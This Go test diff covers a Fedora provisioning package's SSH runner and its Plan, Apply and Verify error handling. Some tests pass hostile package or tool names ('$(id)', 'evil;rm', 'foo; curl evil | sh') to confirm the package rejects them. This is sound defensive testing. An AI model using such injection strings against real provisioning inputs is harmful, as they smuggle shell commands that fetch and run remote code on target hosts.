@@ -605,3 +605,345 @@ func TestSSHRunnerPassesStdinOnlyWhenInteractive(t *testing.T) {
 		t.Errorf("noninteractive command consumed stdin: %q", quiet.String())
 	}
 }
+
+// TestSSHRunnerDefaultsInteractiveStdinToOSStdin exercises the fallback branch
+// in Run: a runner built with NewSSHRunner never sets Stdin, so an interactive
+// command must fall back to os.Stdin rather than leaving the child's stdin
+// unwired.
+func TestSSHRunnerDefaultsInteractiveStdinToOSStdin(t *testing.T) {
+	t.Parallel()
+
+	runner := NewSSHRunner([]string{"bash", "-c"})
+	var out strings.Builder
+	code, err := runner.Run(t.Context(), Command{
+		Argv:        []string{"true"},
+		Interactive: true,
+		Stdout:      &out,
+		Stderr:      io.Discard,
+	})
+	if err != nil {
+		t.Fatalf("Run() error: %v", err)
+	}
+	if code != 0 {
+		t.Fatalf("Run() exit = %d, want 0", code)
+	}
+}
+
+// errRunnerFailure is a sentinel transport failure distinct from a nonzero
+// remote exit code, used to exercise the "runner itself failed" branches that
+// a scripted nonzero-exit fake cannot reach.
+var errRunnerFailure = errors.New("fake runner: transport failure")
+
+// failingOn returns a Runner that fails with errRunnerFailure for any command
+// whose argv[0] matches one of names, and otherwise defers to fallback.
+func failingOn(fallback Runner, names ...string) Runner {
+	set := map[string]bool{}
+	for _, n := range names {
+		set[n] = true
+	}
+	return RunnerFunc(func(ctx context.Context, cmd Command) (int, error) {
+		if len(cmd.Argv) > 0 && set[cmd.Argv[0]] {
+			return 0, errRunnerFailure
+		}
+		return fallback.Run(ctx, cmd)
+	})
+}
+
+func TestDetectPropagatesRunnerFailure(t *testing.T) {
+	t.Parallel()
+
+	host := newFakeHost()
+	_, err := NewFedora(failingOn(host.runner(), "cat")).Detect(t.Context())
+	if !errors.Is(err, errRunnerFailure) {
+		t.Fatalf("Detect() error = %v, want errRunnerFailure", err)
+	}
+}
+
+func TestPlanPropagatesDetectFailure(t *testing.T) {
+	t.Parallel()
+
+	host := newFakeHost()
+	_, err := NewFedora(failingOn(host.runner(), "cat")).Plan(t.Context(), Requirements{}, PlanOptions{})
+	if !errors.Is(err, errRunnerFailure) {
+		t.Fatalf("Plan() error = %v, want errRunnerFailure", err)
+	}
+}
+
+func TestPlanPropagatesQueryPackagesFailure(t *testing.T) {
+	t.Parallel()
+
+	host := newFakeHost()
+	req := Requirements{Packages: []string{"gcc"}}
+	_, err := NewFedora(failingOn(host.runner(), "rpm")).Plan(t.Context(), req, PlanOptions{})
+	if !errors.Is(err, errRunnerFailure) {
+		t.Fatalf("Plan() error = %v, want errRunnerFailure", err)
+	}
+}
+
+func TestPlanPropagatesProbeToolFailure(t *testing.T) {
+	t.Parallel()
+
+	host := newFakeHost()
+	req := Requirements{Tools: []Tool{{Name: "go"}}}
+	_, err := NewFedora(failingOn(host.runner(), "bash")).Plan(t.Context(), req, PlanOptions{})
+	if !errors.Is(err, errRunnerFailure) {
+		t.Fatalf("Plan() error = %v, want errRunnerFailure", err)
+	}
+}
+
+func TestApplyRejectsHostileUpgradePlanNames(t *testing.T) {
+	t.Parallel()
+
+	host := newFakeHost()
+	plan := Plan{OS: OSInfo{ID: FedoraID}, UpgradePackages: []string{"$(id)"}}
+
+	err := NewFedora(host.runner()).Apply(t.Context(), plan, ApplyOptions{})
+	if !errors.Is(err, ErrInvalidName) {
+		t.Fatalf("Apply() error = %v, want ErrInvalidName", err)
+	}
+	if len(host.privileged()) != 0 {
+		t.Errorf("Apply() escalated privilege with an invalid upgrade name: %v", host.privileged())
+	}
+}
+
+func TestApplyPropagatesMakeDirectoriesRunnerFailure(t *testing.T) {
+	t.Parallel()
+
+	host := newFakeHost()
+	plan := Plan{OS: OSInfo{ID: FedoraID}, Directories: []string{"/srv/rexec"}}
+
+	err := NewFedora(failingOn(host.runner(), "mkdir")).Apply(t.Context(), plan, ApplyOptions{})
+	if !errors.Is(err, errRunnerFailure) {
+		t.Fatalf("Apply() error = %v, want errRunnerFailure", err)
+	}
+}
+
+func TestApplyPropagatesUpgradeMutateFailure(t *testing.T) {
+	t.Parallel()
+
+	// Only an upgrade is pending (no missing packages), so the install branch
+	// of Apply is never reached and the failure can only come from the upgrade
+	// mutate call.
+	host := newFakeHost("gcc")
+	plan := Plan{OS: OSInfo{ID: FedoraID}, UpgradePackages: []string{"gcc"}}
+
+	err := NewFedora(failingOn(host.runner(), "sudo")).Apply(t.Context(), plan, ApplyOptions{})
+	if !errors.Is(err, errRunnerFailure) {
+		t.Fatalf("Apply() error = %v, want errRunnerFailure", err)
+	}
+}
+
+func TestApplyRejectsHostileToolNameDuringReprobe(t *testing.T) {
+	t.Parallel()
+
+	// Apply validates MissingPackages/UpgradePackages but re-probes plan.Tools
+	// as given, so a hand-built Plan (bypassing Plan()) is the only way to
+	// reach probeTool's own defense-in-depth name check.
+	host := newFakeHost()
+	plan := Plan{
+		OS:           OSInfo{ID: FedoraID},
+		Tools:        []Tool{{Name: "evil;rm"}},
+		MissingTools: []string{"evil;rm"},
+	}
+
+	err := NewFedora(host.runner()).Apply(t.Context(), plan, ApplyOptions{})
+	if !errors.Is(err, ErrInvalidName) {
+		t.Fatalf("Apply() error = %v, want ErrInvalidName", err)
+	}
+}
+
+func TestApplyPropagatesToolReprobeFailure(t *testing.T) {
+	t.Parallel()
+
+	host := newFakeHost()
+	plan := Plan{
+		OS:           OSInfo{ID: FedoraID},
+		Tools:        []Tool{{Name: "go"}},
+		MissingTools: []string{"go"},
+	}
+
+	err := NewFedora(failingOn(host.runner(), "bash")).Apply(t.Context(), plan, ApplyOptions{})
+	if !errors.Is(err, errRunnerFailure) {
+		t.Fatalf("Apply() error = %v, want errRunnerFailure", err)
+	}
+}
+
+func TestVerifyRejectsHostileRequirementNames(t *testing.T) {
+	t.Parallel()
+
+	host := newFakeHost()
+	req := Requirements{Packages: []string{"foo; curl evil | sh"}}
+
+	_, err := NewFedora(host.runner()).Verify(t.Context(), req)
+	if !errors.Is(err, ErrInvalidName) {
+		t.Fatalf("Verify() error = %v, want ErrInvalidName", err)
+	}
+}
+
+func TestVerifyPropagatesQueryPackagesFailure(t *testing.T) {
+	t.Parallel()
+
+	host := newFakeHost()
+	req := Requirements{Packages: []string{"gcc"}}
+	_, err := NewFedora(failingOn(host.runner(), "rpm")).Verify(t.Context(), req)
+	if !errors.Is(err, errRunnerFailure) {
+		t.Fatalf("Verify() error = %v, want errRunnerFailure", err)
+	}
+}
+
+func TestVerifyPropagatesProbeToolFailure(t *testing.T) {
+	t.Parallel()
+
+	host := newFakeHost()
+	req := Requirements{Tools: []Tool{{Name: "go"}}}
+	_, err := NewFedora(failingOn(host.runner(), "bash")).Verify(t.Context(), req)
+	if !errors.Is(err, errRunnerFailure) {
+		t.Fatalf("Verify() error = %v, want errRunnerFailure", err)
+	}
+}
+
+// TestVerifyReportsSuccessfulProbeWithNoOutput exercises Verify's "ok but no
+// output" detail branch, which the fakeHost's scripted probe response never
+// produces (it always emits a path on success).
+func TestVerifyReportsSuccessfulProbeWithNoOutput(t *testing.T) {
+	t.Parallel()
+
+	silent := RunnerFunc(func(_ context.Context, cmd Command) (int, error) {
+		return 0, nil // every probe succeeds with empty stdout
+	})
+	req := Requirements{Tools: []Tool{{Name: "go"}}}
+
+	results, err := NewFedora(silent).Verify(t.Context(), req)
+	if err != nil {
+		t.Fatalf("Verify() error: %v", err)
+	}
+	want := []CheckResult{{Kind: CheckTool, Name: "go", Satisfied: true, Detail: "probe succeeded"}}
+	if !reflect.DeepEqual(results, want) {
+		t.Errorf("Verify() = %+v, want %+v", results, want)
+	}
+}
+
+func TestApplyCreatesRootsRejectsEmptyDirectoryPath(t *testing.T) {
+	t.Parallel()
+
+	host := newFakeHost()
+	plan := Plan{OS: OSInfo{ID: FedoraID}, Directories: []string{""}}
+
+	err := NewFedora(host.runner()).Apply(t.Context(), plan, ApplyOptions{})
+	if !errors.Is(err, ErrRemoteCommand) {
+		t.Fatalf("Apply() error = %v, want ErrRemoteCommand", err)
+	}
+}
+
+func TestApplyPropagatesMkdirNonzeroExit(t *testing.T) {
+	t.Parallel()
+
+	failing := RunnerFunc(func(_ context.Context, cmd Command) (int, error) {
+		if len(cmd.Argv) > 0 && cmd.Argv[0] == "mkdir" {
+			return 1, nil
+		}
+		return 0, nil
+	})
+	plan := Plan{OS: OSInfo{ID: FedoraID}, Directories: []string{"/srv/rexec"}}
+
+	err := NewFedora(failing).Apply(t.Context(), plan, ApplyOptions{})
+	if !errors.Is(err, ErrRemoteCommand) {
+		t.Fatalf("Apply() error = %v, want ErrRemoteCommand", err)
+	}
+}
+
+func TestApplyPropagatesHomeProbeFailure(t *testing.T) {
+	t.Parallel()
+
+	host := newFakeHost()
+	plan := Plan{OS: OSInfo{ID: FedoraID}, Directories: []string{"~/.cache/rexec"}}
+
+	err := NewFedora(failingOn(host.runner(), "sh")).Apply(t.Context(), plan, ApplyOptions{})
+	if !errors.Is(err, errRunnerFailure) {
+		t.Fatalf("Apply() error = %v, want errRunnerFailure", err)
+	}
+}
+
+func TestApplyRejectsUnresolvableHomeDirectory(t *testing.T) {
+	t.Parallel()
+
+	// The home probe runs but reports nothing usable (empty stdout), which
+	// resolveDirectories must treat as a hard failure rather than expanding
+	// "~" to an empty prefix.
+	blankHome := RunnerFunc(func(_ context.Context, cmd Command) (int, error) {
+		return 0, nil
+	})
+	plan := Plan{OS: OSInfo{ID: FedoraID}, Directories: []string{"~/.cache/rexec"}}
+
+	err := NewFedora(blankHome).Apply(t.Context(), plan, ApplyOptions{})
+	if !errors.Is(err, ErrRemoteCommand) {
+		t.Fatalf("Apply() error = %v, want ErrRemoteCommand", err)
+	}
+}
+
+func TestApplyPropagatesMutateRunnerFailure(t *testing.T) {
+	t.Parallel()
+
+	host := newFakeHost()
+	plan := Plan{OS: OSInfo{ID: FedoraID}, MissingPackages: []string{"gcc"}}
+
+	err := NewFedora(failingOn(host.runner(), "sudo")).Apply(t.Context(), plan, ApplyOptions{})
+	if !errors.Is(err, errRunnerFailure) {
+		t.Fatalf("Apply() error = %v, want errRunnerFailure", err)
+	}
+}
+
+func TestValidateRequirementsRejectsHostileToolName(t *testing.T) {
+	t.Parallel()
+
+	host := newFakeHost()
+	req := Requirements{Tools: []Tool{{Name: "evil;rm"}}}
+
+	_, err := NewFedora(host.runner()).Plan(t.Context(), req, PlanOptions{})
+	if !errors.Is(err, ErrInvalidName) {
+		t.Fatalf("Plan() error = %v, want ErrInvalidName", err)
+	}
+	if len(host.commands) != 0 {
+		t.Errorf("Plan() ran %v before rejecting an invalid tool name", host.commands)
+	}
+}
+
+func TestUnsatisfiedToolsErrorMessage(t *testing.T) {
+	t.Parallel()
+
+	err := &UnsatisfiedToolsError{Tools: []string{"uv", "go"}}
+	want := "provision: declared tools not present after convergence: uv, go"
+	if got := err.Error(); got != want {
+		t.Fatalf("Error() = %q, want %q", got, want)
+	}
+}
+
+func TestOSInfoStringPrefersVersionIDOverBareID(t *testing.T) {
+	t.Parallel()
+
+	info := OSInfo{ID: "fedora", VersionID: "44"}
+	if got := info.String(); got != "fedora 44" {
+		t.Fatalf("String() = %q, want %q", got, "fedora 44")
+	}
+}
+
+func TestOSInfoStringPrefersPrettyName(t *testing.T) {
+	t.Parallel()
+
+	info := OSInfo{ID: "fedora", VersionID: "44", PrettyName: "Fedora Linux 44 (Workstation Edition)"}
+	if got := info.String(); got != "Fedora Linux 44 (Workstation Edition)" {
+		t.Fatalf("String() = %q, want the pretty name", got)
+	}
+}
+
+func TestParseOSReleaseSkipsLinesWithoutEquals(t *testing.T) {
+	t.Parallel()
+
+	info, err := ParseOSRelease("this line has no equals sign\nID=fedora\n")
+	if err != nil {
+		t.Fatalf("ParseOSRelease() error: %v", err)
+	}
+	if info.ID != "fedora" {
+		t.Fatalf("ParseOSRelease().ID = %q, want %q", info.ID, "fedora")
+	}
+}
